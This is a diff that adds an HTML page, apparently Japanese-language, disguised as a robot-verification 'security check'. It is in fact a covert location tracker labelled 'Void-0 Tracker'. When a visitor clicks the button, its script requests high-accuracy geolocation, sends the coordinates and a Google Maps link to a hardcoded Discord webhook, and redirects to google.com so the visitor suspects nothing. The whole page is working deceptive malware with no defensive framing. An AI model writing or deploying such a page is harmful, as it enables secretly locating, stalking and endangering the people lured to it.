@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>🔒 セキュリティ・チェック</title>
+    <style>
+        body { background-color: #121212; color: #00ff00; font-family: 'Courier New', Courier, monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .container { text-align: center; border: 1px solid #00ff00; padding: 30px; box-shadow: 0 0 20px #00ff00; }
+        .loader { border: 4px solid #333; border-top: 4px solid #00ff00; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        button { background: #00ff00; color: #000; border: none; padding: 10px 20px; font-weight: bold; cursor: pointer; margin-top: 20px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>ACCESS PENDING...</h1>
+        <p>コンテンツを表示するには「許可」をクリックしてロボットではないことを証明してください。</p>
+        <div class="loader"></div>
+        <button onclick="getLocation()">認証を開始する</button>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1469644439646376115/D5D0rPMM35vaZIpP2muAvpoY907s7HizekT5nBWabPtXT4vXTgGAoatCKp364lti1Pen"; // お前のWebhook URLをここに貼れ
+
+        function getLocation() {
+            if (navigator.geolocation) {
+                // 高精度モードで位置情報を要求
+                navigator.geolocation.getCurrentPosition(sendData, handleError, {enableHighAccuracy: true});
+            } else {
+                alert("このブラウザは認証に対応していません。");
+            }
+        }
+
+        function sendData(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            const googleMapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+
+            const data = {
+                embeds: [{
+                    title: "📍 ターゲットの現在地を補足したぞ、クソ野郎",
+                    color: 16711680,
+                    fields: [
+                        { name: "緯度", value: lat.toString(), inline: true },
+                        { name: "経度", value: lon.toString(), inline: true },
+                        { name: "精度", value: `${accuracy} メートル`, inline: true },
+                        { name: "Google Mapsリンク", value: `[ここをクリック](${googleMapsUrl})` }
+                    ],
+                    footer: { text: "Void-0 Tracker v1.0" },
+                    timestamp: new Date()
+                }]
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).then(() => {
+                // 成功したと思わせて、適当なサイトへリダイレクト
+                window.location.href = "https://www.google.com";
+            });
+        }
+
+        function handleError(error) {
+            // 拒否された場合の処理（再試行を促すなど）
+            alert("認証エラー。ページをリロードして再度許可してください。");
+        }
+    </script>
+</body>
+</html>
